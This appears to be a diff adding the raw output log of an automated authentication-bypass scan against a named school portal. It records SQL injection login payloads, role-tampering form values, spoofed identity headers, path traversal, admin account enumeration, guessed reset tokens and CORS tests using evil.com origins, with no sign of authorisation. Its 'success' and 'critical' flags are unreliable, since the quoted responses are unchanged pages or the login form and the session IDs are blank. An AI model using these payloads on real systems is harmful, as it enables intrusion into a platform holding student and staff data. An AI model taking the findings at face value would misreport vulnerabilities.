@@ -1,0 +1,424 @@
+========================================
+Advanced Authentication Bypass Testing
+Target: https://portal.cloudcampus24.com
+Date: Sat Jan 24 11:38:06 UTC 2026
+========================================
+
+[+] Logging in...
+[+] Authenticated
+
+[1] ASP.NET Authentication Cookie Analysis
+===========================================
+[*] Auth Cookie Length: 0
+[*] Auth Cookie (first 80 chars): 
+
+[*] Attempting Base64 decode...
+
+[*] URL decoded cookie:
+
+[2] Forms Authentication Ticket Tampering
+==========================================
+[*] Testing cookie modifications...
+[*] Testing modified cookie: admin...
+Response code: 404
+[*] Testing modified cookie: Admin@dcc...
+Response code: 404
+[*] Testing modified cookie: admin...
+Response code: 404
+[*] Testing modified cookie: =Admin@dcc...
+Response code: 404
+
+[3] Role Manipulation via Hidden Fields
+========================================
+[*] Testing payload: Role=Admin
+[!] POSSIBLE SUCCESS - Role might be changed!
+    <link href="/Content/admin-css?v=TB45Ue8lCH4132foaB2q2bfakgNT6wg0FZZ0iFT_-hg1" rel="stylesheet"/>
+    <script src="/bundles/admin-js?v=dtT8lLcoRAAh1Qbs_qq2GeQnxM_47xrVges8RAi8vSg1"></script>
+            <nav class="navbar navbar-static-top" role="navigation">
+                <a href="#" class="sidebar-toggle" data-toggle="offcanvas" role="button">
+<div class="modal fade" id="myModal" role="dialog" aria-labelledby="myModalLabel" aria-hidden="true" data-backdrop="static" data-keyboard="false">
+[*] Testing payload: Role=Teacher
+[!] POSSIBLE SUCCESS - Role might be changed!
+    <link href="/Content/admin-css?v=TB45Ue8lCH4132foaB2q2bfakgNT6wg0FZZ0iFT_-hg1" rel="stylesheet"/>
+    <script src="/bundles/admin-js?v=dtT8lLcoRAAh1Qbs_qq2GeQnxM_47xrVges8RAi8vSg1"></script>
+            <nav class="navbar navbar-static-top" role="navigation">
+                <a href="#" class="sidebar-toggle" data-toggle="offcanvas" role="button">
+<div class="modal fade" id="myModal" role="dialog" aria-labelledby="myModalLabel" aria-hidden="true" data-backdrop="static" data-keyboard="false">
+[*] Testing payload: Roles=Admin,Teacher
+[!] POSSIBLE SUCCESS - Role might be changed!
+    <link href="/Content/admin-css?v=TB45Ue8lCH4132foaB2q2bfakgNT6wg0FZZ0iFT_-hg1" rel="stylesheet"/>
+    <script src="/bundles/admin-js?v=dtT8lLcoRAAh1Qbs_qq2GeQnxM_47xrVges8RAi8vSg1"></script>
+            <nav class="navbar navbar-static-top" role="navigation">
+                <a href="#" class="sidebar-toggle" data-toggle="offcanvas" role="button">
+<div class="modal fade" id="myModal" role="dialog" aria-labelledby="myModalLabel" aria-hidden="true" data-backdrop="static" data-keyboard="false">
+[*] Testing payload: IsAdmin=true
+[!] POSSIBLE SUCCESS - Role might be changed!
+    <link href="/Content/admin-css?v=TB45Ue8lCH4132foaB2q2bfakgNT6wg0FZZ0iFT_-hg1" rel="stylesheet"/>
+    <script src="/bundles/admin-js?v=dtT8lLcoRAAh1Qbs_qq2GeQnxM_47xrVges8RAi8vSg1"></script>
+            <nav class="navbar navbar-static-top" role="navigation">
+                <a href="#" class="sidebar-toggle" data-toggle="offcanvas" role="button">
+<div class="modal fade" id="myModal" role="dialog" aria-labelledby="myModalLabel" aria-hidden="true" data-backdrop="static" data-keyboard="false">
+[*] Testing payload: IsTeacher=true
+[!] POSSIBLE SUCCESS - Role might be changed!
+    <link href="/Content/admin-css?v=TB45Ue8lCH4132foaB2q2bfakgNT6wg0FZZ0iFT_-hg1" rel="stylesheet"/>
+    <script src="/bundles/admin-js?v=dtT8lLcoRAAh1Qbs_qq2GeQnxM_47xrVges8RAi8vSg1"></script>
+            <nav class="navbar navbar-static-top" role="navigation">
+                <a href="#" class="sidebar-toggle" data-toggle="offcanvas" role="button">
+<div class="modal fade" id="myModal" role="dialog" aria-labelledby="myModalLabel" aria-hidden="true" data-backdrop="static" data-keyboard="false">
+[*] Testing payload: RoleId=1
+[!] POSSIBLE SUCCESS - Role might be changed!
+    <link href="/Content/admin-css?v=TB45Ue8lCH4132foaB2q2bfakgNT6wg0FZZ0iFT_-hg1" rel="stylesheet"/>
+    <script src="/bundles/admin-js?v=dtT8lLcoRAAh1Qbs_qq2GeQnxM_47xrVges8RAi8vSg1"></script>
+            <nav class="navbar navbar-static-top" role="navigation">
+                <a href="#" class="sidebar-toggle" data-toggle="offcanvas" role="button">
+<div class="modal fade" id="myModal" role="dialog" aria-labelledby="myModalLabel" aria-hidden="true" data-backdrop="static" data-keyboard="false">
+[*] Testing payload: RoleId=2
+[!] POSSIBLE SUCCESS - Role might be changed!
+    <link href="/Content/admin-css?v=TB45Ue8lCH4132foaB2q2bfakgNT6wg0FZZ0iFT_-hg1" rel="stylesheet"/>
+    <script src="/bundles/admin-js?v=dtT8lLcoRAAh1Qbs_qq2GeQnxM_47xrVges8RAi8vSg1"></script>
+            <nav class="navbar navbar-static-top" role="navigation">
+                <a href="#" class="sidebar-toggle" data-toggle="offcanvas" role="button">
+<div class="modal fade" id="myModal" role="dialog" aria-labelledby="myModalLabel" aria-hidden="true" data-backdrop="static" data-keyboard="false">
+[*] Testing payload: UserRole=Admin
+[!] POSSIBLE SUCCESS - Role might be changed!
+    <link href="/Content/admin-css?v=TB45Ue8lCH4132foaB2q2bfakgNT6wg0FZZ0iFT_-hg1" rel="stylesheet"/>
+    <script src="/bundles/admin-js?v=dtT8lLcoRAAh1Qbs_qq2GeQnxM_47xrVges8RAi8vSg1"></script>
+            <nav class="navbar navbar-static-top" role="navigation">
+                <a href="#" class="sidebar-toggle" data-toggle="offcanvas" role="button">
+<div class="modal fade" id="myModal" role="dialog" aria-labelledby="myModalLabel" aria-hidden="true" data-backdrop="static" data-keyboard="false">
+[*] Testing payload: AccountType=Admin
+[!] POSSIBLE SUCCESS - Role might be changed!
+    <link href="/Content/admin-css?v=TB45Ue8lCH4132foaB2q2bfakgNT6wg0FZZ0iFT_-hg1" rel="stylesheet"/>
+    <script src="/bundles/admin-js?v=dtT8lLcoRAAh1Qbs_qq2GeQnxM_47xrVges8RAi8vSg1"></script>
+            <nav class="navbar navbar-static-top" role="navigation">
+                <a href="#" class="sidebar-toggle" data-toggle="offcanvas" role="button">
+<div class="modal fade" id="myModal" role="dialog" aria-labelledby="myModalLabel" aria-hidden="true" data-backdrop="static" data-keyboard="false">
+[*] Testing payload: Permission=Admin
+[!] POSSIBLE SUCCESS - Role might be changed!
+    <link href="/Content/admin-css?v=TB45Ue8lCH4132foaB2q2bfakgNT6wg0FZZ0iFT_-hg1" rel="stylesheet"/>
+    <script src="/bundles/admin-js?v=dtT8lLcoRAAh1Qbs_qq2GeQnxM_47xrVges8RAi8vSg1"></script>
+            <nav class="navbar navbar-static-top" role="navigation">
+                <a href="#" class="sidebar-toggle" data-toggle="offcanvas" role="button">
+<div class="modal fade" id="myModal" role="dialog" aria-labelledby="myModalLabel" aria-hidden="true" data-backdrop="static" data-keyboard="false">
+[*] Testing payload: Level=9
+[!] POSSIBLE SUCCESS - Role might be changed!
+    <link href="/Content/admin-css?v=TB45Ue8lCH4132foaB2q2bfakgNT6wg0FZZ0iFT_-hg1" rel="stylesheet"/>
+    <script src="/bundles/admin-js?v=dtT8lLcoRAAh1Qbs_qq2GeQnxM_47xrVges8RAi8vSg1"></script>
+            <nav class="navbar navbar-static-top" role="navigation">
+                <a href="#" class="sidebar-toggle" data-toggle="offcanvas" role="button">
+<div class="modal fade" id="myModal" role="dialog" aria-labelledby="myModalLabel" aria-hidden="true" data-backdrop="static" data-keyboard="false">
+[*] Testing payload: Privilege=Admin
+[!] POSSIBLE SUCCESS - Role might be changed!
+    <link href="/Content/admin-css?v=TB45Ue8lCH4132foaB2q2bfakgNT6wg0FZZ0iFT_-hg1" rel="stylesheet"/>
+    <script src="/bundles/admin-js?v=dtT8lLcoRAAh1Qbs_qq2GeQnxM_47xrVges8RAi8vSg1"></script>
+            <nav class="navbar navbar-static-top" role="navigation">
+                <a href="#" class="sidebar-toggle" data-toggle="offcanvas" role="button">
+<div class="modal fade" id="myModal" role="dialog" aria-labelledby="myModalLabel" aria-hidden="true" data-backdrop="static" data-keyboard="false">
+
+[4] SQL Injection in Authentication Flow
+==========================================
+[*] Testing SQL payload: Admin@dcc' OR '1'='1...
+[!] POSSIBLE SQL INJECTION SUCCESS!
+    <link href="/Content/admin-css?v=TB45Ue8lCH4132foaB2q2bfakgNT6wg0FZZ0iFT_-hg1" rel="stylesheet"/>
+        <span class="text-bold">Welcome to </span>
+    <h2><span class="text-info">A single platform for students, parents, teachers and admins.</span></h2>
+<form action="/UserAuth/Login" class="form-signin" method="post" role="form"><input name="__RequestVerificationToken" type="hidden" value="K1Iusdx4JU10QTfmGoGvAmHe5xVqnrYqZuK0SRtK9Ocn5SPe7PgNiLK4loR4JjM9_AncBuDViG4xAR_PX40nthOUxnW8eIIwvhJX1Q_JByU1" /><div class="validation-summary-errors text-danger"><ul><li style="display:none"></li>
+                    <label class="control-label" for="UserName">Login ID</label>
+[!] CRITICAL - Admin access via SQL injection!
+[*] Testing SQL payload: Admin@dcc' OR 1=1--...
+[!] POSSIBLE SQL INJECTION SUCCESS!
+    <link href="/Content/admin-css?v=TB45Ue8lCH4132foaB2q2bfakgNT6wg0FZZ0iFT_-hg1" rel="stylesheet"/>
+        <span class="text-bold">Welcome to </span>
+    <h2><span class="text-info">A single platform for students, parents, teachers and admins.</span></h2>
+<form action="/UserAuth/Login" class="form-signin" method="post" role="form"><input name="__RequestVerificationToken" type="hidden" value="GICnNAkXaoGWZVexvSwwAqmcrmWTeYxNPCAGglxPZtmzZvcR5VQsx_pK1OOxWrq6xgFXPH5zac3OuddeoKoq6f2DPM3oDkgUy96JpFrHJYY1" /><div class="validation-summary-errors text-danger"><ul><li style="display:none"></li>
+                    <label class="control-label" for="UserName">Login ID</label>
+[!] CRITICAL - Admin access via SQL injection!
+[*] Testing SQL payload: Admin@dcc' OR 'a'='a...
+[!] POSSIBLE SQL INJECTION SUCCESS!
+    <link href="/Content/admin-css?v=TB45Ue8lCH4132foaB2q2bfakgNT6wg0FZZ0iFT_-hg1" rel="stylesheet"/>
+        <span class="text-bold">Welcome to </span>
+    <h2><span class="text-info">A single platform for students, parents, teachers and admins.</span></h2>
+<form action="/UserAuth/Login" class="form-signin" method="post" role="form"><input name="__RequestVerificationToken" type="hidden" value="RtaV7PM0kdBxosMtueMiUlRjfNzgkMuZz1mnEXinloxWrASN3H3VSFBNnOjXut2hdg1f5JrP02zBtiPvqOkzG8ACjAQR3Xy6Ep1vknatsIk1" /><div class="validation-summary-errors text-danger"><ul><li style="display:none"></li>
+                    <label class="control-label" for="UserName">Login ID</label>
+[!] CRITICAL - Admin access via SQL injection!
+[*] Testing SQL payload: Admin@dcc'--...
+[!] POSSIBLE SQL INJECTION SUCCESS!
+    <link href="/Content/admin-css?v=TB45Ue8lCH4132foaB2q2bfakgNT6wg0FZZ0iFT_-hg1" rel="stylesheet"/>
+        <span class="text-bold">Welcome to </span>
+    <h2><span class="text-info">A single platform for students, parents, teachers and admins.</span></h2>
+<form action="/UserAuth/Login" class="form-signin" method="post" role="form"><input name="__RequestVerificationToken" type="hidden" value="mRastobztRGIjrGv-EdOpTu1O_UqmUee1swD8fhRPEL2kX0P1eqJQUQWvrS6Cbc0knEzAV0-nHbVWoEXbL94XdS3rndKYlalbefVBrNCJF41" /><div class="validation-summary-errors text-danger"><ul><li style="display:none"></li>
+                    <label class="control-label" for="UserName">Login ID</label>
+[!] CRITICAL - Admin access via SQL injection!
+[*] Testing SQL payload: Admin@dcc' #...
+[!] POSSIBLE SQL INJECTION SUCCESS!
+    <link href="/Content/admin-css?v=TB45Ue8lCH4132foaB2q2bfakgNT6wg0FZZ0iFT_-hg1" rel="stylesheet"/>
+        <span class="text-bold">Welcome to </span>
+    <h2><span class="text-info">A single platform for students, parents, teachers and admins.</span></h2>
+<form action="/UserAuth/Login" class="form-signin" method="post" role="form"><input name="__RequestVerificationToken" type="hidden" value="sJYs-UTbWxaTyeeA37ZdSVr5g0d6CH3b0PSFtJ8on7SQKtrioWc1D_tq35qglCHCqEwhekG351bjJ2GDzglMEyDueR0GScMm3PtNQruvtME1" /><div class="validation-summary-errors text-danger"><ul><li style="display:none"></li>
+                    <label class="control-label" for="UserName">Login ID</label>
+[!] CRITICAL - Admin access via SQL injection!
+[*] Testing SQL payload: Admin@dcc' /*...
+[!] POSSIBLE SQL INJECTION SUCCESS!
+    <link href="/Content/admin-css?v=TB45Ue8lCH4132foaB2q2bfakgNT6wg0FZZ0iFT_-hg1" rel="stylesheet"/>
+        <span class="text-bold">Welcome to </span>
+    <h2><span class="text-info">A single platform for students, parents, teachers and admins.</span></h2>
+<form action="/UserAuth/Login" class="form-signin" method="post" role="form"><input name="__RequestVerificationToken" type="hidden" value="R6IZor2vbyB4k7-AJqd47w_2GA6R5qZAuh27NkG85PJ70TMBTJqm1rntE1N4E1KN3taml7hHb24bB73lYsPh4s1zB3Ae3KioyMifbbxKw_01" /><div class="validation-summary-errors text-danger"><ul><li style="display:none"></li>
+                    <label class="control-label" for="UserName">Login ID</label>
+[!] CRITICAL - Admin access via SQL injection!
+[*] Testing SQL payload: Admin@dcc' OR UserName='Admin@dcc...
+[!] POSSIBLE SQL INJECTION SUCCESS!
+    <link href="/Content/admin-css?v=TB45Ue8lCH4132foaB2q2bfakgNT6wg0FZZ0iFT_-hg1" rel="stylesheet"/>
+        <span class="text-bold">Welcome to </span>
+    <h2><span class="text-info">A single platform for students, parents, teachers and admins.</span></h2>
+<form action="/UserAuth/Login" class="form-signin" method="post" role="form"><input name="__RequestVerificationToken" type="hidden" value="i3S9btB5c9UZUsu-7NPHbelY5vUiYqVZzm_Gz_D4v6rZ3RZwqxKHx0tsPYTHmBkYV7mZkw10o1aw8JFnQHoEXqyWElkn1VlZsdl5Abo3-vY1" /><div class="validation-summary-errors text-danger"><ul><li style="display:none"></li>
+                    <label class="control-label" for="UserName">Login ID</label>
+[!] CRITICAL - Admin access via SQL injection!
+[*] Testing SQL payload: ' OR UserName LIKE 'Admin%'--...
+[!] POSSIBLE SQL INJECTION SUCCESS!
+    <link href="/Content/admin-css?v=TB45Ue8lCH4132foaB2q2bfakgNT6wg0FZZ0iFT_-hg1" rel="stylesheet"/>
+        <span class="text-bold">Welcome to </span>
+    <h2><span class="text-info">A single platform for students, parents, teachers and admins.</span></h2>
+<form action="/UserAuth/Login" class="form-signin" method="post" role="form"><input name="__RequestVerificationToken" type="hidden" value="_MU7YhwmrsBcXDJEulCrgxNMkZjz7Y-dzlNKqhyHPWNWn7TocnSuhE4R_L5n71PeylrBZN1QWXXBdxrMA71rrp2bO-CRmAySwDZxgW-Mp_U1" /><div class="validation-summary-errors text-danger"><ul><li style="display:none"></li>
+                    <label class="control-label" for="UserName">Login ID</label>
+[!] CRITICAL - Admin access via SQL injection!
+[*] Testing SQL payload: ' OR UserName IN ('Admin@dcc')--...
+[!] POSSIBLE SQL INJECTION SUCCESS!
+    <link href="/Content/admin-css?v=TB45Ue8lCH4132foaB2q2bfakgNT6wg0FZZ0iFT_-hg1" rel="stylesheet"/>
+        <span class="text-bold">Welcome to </span>
+    <h2><span class="text-info">A single platform for students, parents, teachers and admins.</span></h2>
+<form action="/UserAuth/Login" class="form-signin" method="post" role="form"><input name="__RequestVerificationToken" type="hidden" value="ru2xwAgfSZLivY2ikPJBiwNpo6845wZFALF1PbJJMcfbmWXejsMDUV9z-k6-ioDlw9pNOuq_3vRGNPGQEKEy-wMPGkGjxxx3IY6LaMht8Io1" /><div class="validation-summary-errors text-danger"><ul><li style="display:none"></li>
+                    <label class="control-label" for="UserName">Login ID</label>
+[!] CRITICAL - Admin access via SQL injection!
+[*] Testing SQL payload: ' UNION SELECT 'Admin@dcc','known_hash',...
+[!] POSSIBLE SQL INJECTION SUCCESS!
+    <link href="/Content/admin-css?v=TB45Ue8lCH4132foaB2q2bfakgNT6wg0FZZ0iFT_-hg1" rel="stylesheet"/>
+        <span class="text-bold">Welcome to </span>
+    <h2><span class="text-info">A single platform for students, parents, teachers and admins.</span></h2>
+<form action="/UserAuth/Login" class="form-signin" method="post" role="form"><input name="__RequestVerificationToken" type="hidden" value="7rwTW9rk9MuXNGqBi1L57hpkW7f3wVXWgh5OgJT9T6NPd14v87EyaUy9c8uzvgdVgQnGUHDF8mL5osL1olj1s76kfA2otSzD1oJ8qC1O3ow1" /><div class="validation-summary-errors text-danger"><ul><li style="display:none"></li>
+                    <label class="control-label" for="UserName">Login ID</label>
+[!] CRITICAL - Admin access via SQL injection!
+
+[5] Authentication Bypass via Headers
+=======================================
+[*] Testing header: X-Original-User: Admin@dcc
+Response: 404
+[*] Testing header: X-Forwarded-User: Admin@dcc
+Response: 404
+[*] Testing header: X-User: Admin@dcc
+Response: 404
+[*] Testing header: X-Auth-User: Admin@dcc
+Response: 404
+[*] Testing header: User: Admin@dcc
+Response: 404
+[*] Testing header: X-Forwarded-For: 127.0.0.1
+Response: 404
+[*] Testing header: X-Real-IP: 127.0.0.1
+Response: 404
+[*] Testing header: Client-IP: 127.0.0.1
+Response: 404
+[*] Testing header: X-Client-IP: 127.0.0.1
+Response: 404
+[*] Testing header: True-Client-IP: 127.0.0.1
+Response: 404
+[*] Testing header: X-ProxyUser-Dn: Admin@dcc
+Response: 404
+
+[6] Path Traversal in Authentication Endpoints
+===============================================
+[*] Testing path: /UserAuth/../../Admin/Login
+Response: 404
+[*] Testing path: /UserAuth/../Admin
+Response: 404
+[*] Testing path: /UserAuth/%2e%2e/Admin
+Response: 404
+[*] Testing path: //Admin
+Response: 404
+[*] Testing path: /./Admin/./.
+Response: 404
+[*] Testing path: /Admin;.aspx
+Response: 404
+[*] Testing path: /Admin.aspx;.jpg
+Response: 404
+
+[7] Account Enumeration for Admin Users
+=========================================
+[*] Testing user: admin@dcc
+Response: 200
+[+] User exists: admin@dcc
+Name
+Name
+Name
+Name
+[!] Role information leaked!
+    <link href="/Content/admin-css?v=TB45Ue8lCH4132foaB2q2bfakgNT6wg0FZZ0iFT_-hg1" rel="stylesheet"/>
+    <script src="/bundles/admin-js?v=dtT8lLcoRAAh1Qbs_qq2GeQnxM_47xrVges8RAi8vSg1"></script>
+            <nav class="navbar navbar-static-top" role="navigation">
+[*] Testing user: Admin@dcc
+Response: 200
+[+] User exists: Admin@dcc
+Name
+Name
+Name
+Name
+[!] Role information leaked!
+    <link href="/Content/admin-css?v=TB45Ue8lCH4132foaB2q2bfakgNT6wg0FZZ0iFT_-hg1" rel="stylesheet"/>
+    <script src="/bundles/admin-js?v=dtT8lLcoRAAh1Qbs_qq2GeQnxM_47xrVges8RAi8vSg1"></script>
+            <nav class="navbar navbar-static-top" role="navigation">
+[*] Testing user: ADMIN@dcc
+Response: 200
+[+] User exists: ADMIN@dcc
+Name
+Name
+Name
+Name
+[!] Role information leaked!
+    <link href="/Content/admin-css?v=TB45Ue8lCH4132foaB2q2bfakgNT6wg0FZZ0iFT_-hg1" rel="stylesheet"/>
+    <script src="/bundles/admin-js?v=dtT8lLcoRAAh1Qbs_qq2GeQnxM_47xrVges8RAi8vSg1"></script>
+            <nav class="navbar navbar-static-top" role="navigation">
+[*] Testing user: administrator@dcc
+Response: 200
+[+] User exists: administrator@dcc
+Name
+Name
+Name
+Name
+[!] Role information leaked!
+    <link href="/Content/admin-css?v=TB45Ue8lCH4132foaB2q2bfakgNT6wg0FZZ0iFT_-hg1" rel="stylesheet"/>
+    <script src="/bundles/admin-js?v=dtT8lLcoRAAh1Qbs_qq2GeQnxM_47xrVges8RAi8vSg1"></script>
+            <nav class="navbar navbar-static-top" role="navigation">
+[*] Testing user: root@dcc
+Response: 200
+[+] User exists: root@dcc
+Name
+Name
+Name
+Name
+[!] Role information leaked!
+    <link href="/Content/admin-css?v=TB45Ue8lCH4132foaB2q2bfakgNT6wg0FZZ0iFT_-hg1" rel="stylesheet"/>
+    <script src="/bundles/admin-js?v=dtT8lLcoRAAh1Qbs_qq2GeQnxM_47xrVges8RAi8vSg1"></script>
+            <nav class="navbar navbar-static-top" role="navigation">
+[*] Testing user: sysadmin@dcc
+Response: 200
+[+] User exists: sysadmin@dcc
+Name
+Name
+Name
+Name
+[!] Role information leaked!
+    <link href="/Content/admin-css?v=TB45Ue8lCH4132foaB2q2bfakgNT6wg0FZZ0iFT_-hg1" rel="stylesheet"/>
+    <script src="/bundles/admin-js?v=dtT8lLcoRAAh1Qbs_qq2GeQnxM_47xrVges8RAi8vSg1"></script>
+            <nav class="navbar navbar-static-top" role="navigation">
+[*] Testing user: teacher@dcc
+Response: 200
+[+] User exists: teacher@dcc
+Name
+Name
+Name
+Name
+[!] Role information leaked!
+    <link href="/Content/admin-css?v=TB45Ue8lCH4132foaB2q2bfakgNT6wg0FZZ0iFT_-hg1" rel="stylesheet"/>
+    <script src="/bundles/admin-js?v=dtT8lLcoRAAh1Qbs_qq2GeQnxM_47xrVges8RAi8vSg1"></script>
+            <nav class="navbar navbar-static-top" role="navigation">
+[*] Testing user: TEACHER001@dcc
+Response: 200
+[+] User exists: TEACHER001@dcc
+Name
+Name
+Name
+Name
+[!] Role information leaked!
+    <link href="/Content/admin-css?v=TB45Ue8lCH4132foaB2q2bfakgNT6wg0FZZ0iFT_-hg1" rel="stylesheet"/>
+    <script src="/bundles/admin-js?v=dtT8lLcoRAAh1Qbs_qq2GeQnxM_47xrVges8RAi8vSg1"></script>
+            <nav class="navbar navbar-static-top" role="navigation">
+[*] Testing user: TEACHER002@dcc
+Response: 200
+[+] User exists: TEACHER002@dcc
+Name
+Name
+Name
+Name
+[!] Role information leaked!
+    <link href="/Content/admin-css?v=TB45Ue8lCH4132foaB2q2bfakgNT6wg0FZZ0iFT_-hg1" rel="stylesheet"/>
+    <script src="/bundles/admin-js?v=dtT8lLcoRAAh1Qbs_qq2GeQnxM_47xrVges8RAi8vSg1"></script>
+            <nav class="navbar navbar-static-top" role="navigation">
+[*] Testing user: FAC001@dcc
+Response: 200
+[+] User exists: FAC001@dcc
+Name
+Name
+Name
+Name
+[!] Role information leaked!
+    <link href="/Content/admin-css?v=TB45Ue8lCH4132foaB2q2bfakgNT6wg0FZZ0iFT_-hg1" rel="stylesheet"/>
+    <script src="/bundles/admin-js?v=dtT8lLcoRAAh1Qbs_qq2GeQnxM_47xrVges8RAi8vSg1"></script>
+            <nav class="navbar navbar-static-top" role="navigation">
+[*] Testing user: FAC002@dcc
+Response: 200
+[+] User exists: FAC002@dcc
+Name
+Name
+Name
+Name
+[!] Role information leaked!
+    <link href="/Content/admin-css?v=TB45Ue8lCH4132foaB2q2bfakgNT6wg0FZZ0iFT_-hg1" rel="stylesheet"/>
+    <script src="/bundles/admin-js?v=dtT8lLcoRAAh1Qbs_qq2GeQnxM_47xrVges8RAi8vSg1"></script>
+            <nav class="navbar navbar-static-top" role="navigation">
+[*] Testing user: principal@dcc
+Response: 200
+[+] User exists: principal@dcc
+Name
+Name
+Name
+Name
+[!] Role information leaked!
+    <link href="/Content/admin-css?v=TB45Ue8lCH4132foaB2q2bfakgNT6wg0FZZ0iFT_-hg1" rel="stylesheet"/>
+    <script src="/bundles/admin-js?v=dtT8lLcoRAAh1Qbs_qq2GeQnxM_47xrVges8RAi8vSg1"></script>
+            <nav class="navbar navbar-static-top" role="navigation">
+[*] Testing user: dean@dcc
+Response: 200
+[+] User exists: dean@dcc
+Name
+Name
+Name
+Name
+[!] Role information leaked!
+    <link href="/Content/admin-css?v=TB45Ue8lCH4132foaB2q2bfakgNT6wg0FZZ0iFT_-hg1" rel="stylesheet"/>
+    <script src="/bundles/admin-js?v=dtT8lLcoRAAh1Qbs_qq2GeQnxM_47xrVges8RAi8vSg1"></script>
+            <nav class="navbar navbar-static-top" role="navigation">
+
+[8] Password Reset Token Manipulation
+=======================================
+[*] Checking password reset endpoint...
+Reset page status: 200
+[*] Password reset requested for Admin@dcc
+[*] Testing token: 123456
+Response: 302
+[*] Testing token: 000000
+Response: 302
+[*] Testing token: 111111
+Response: 302
+[*] Testing token: Admin@dcc
+Response: 302
+[*] Testing token: 366cf6d65950f1beb3b55463accf30e1
+Response: 302
+[*] Testing token: 20260124
+Response: 302
+
+[9] Testing Session Fixation
+==============================
+[*] Creating pre-auth session...
+Pre-auth session ID: 
+Post-auth session ID: 
+[!] VULNERABILITY - Session fixation possible (session ID unchanged after auth)
+
+[10] Testing CORS Misconfiguration
+===================================
+[*] Testing origin: http://evil.com
+[*] Testing origin: http://dcc-evil.com
+[*] Testing origin: http://portal.cloudcampus24.com.evil.com
+[*] Testing origin: null
+
+========================================
+Authentication Bypass Testing Complete
+Results saved to: auth_bypass_results.txt
+========================================
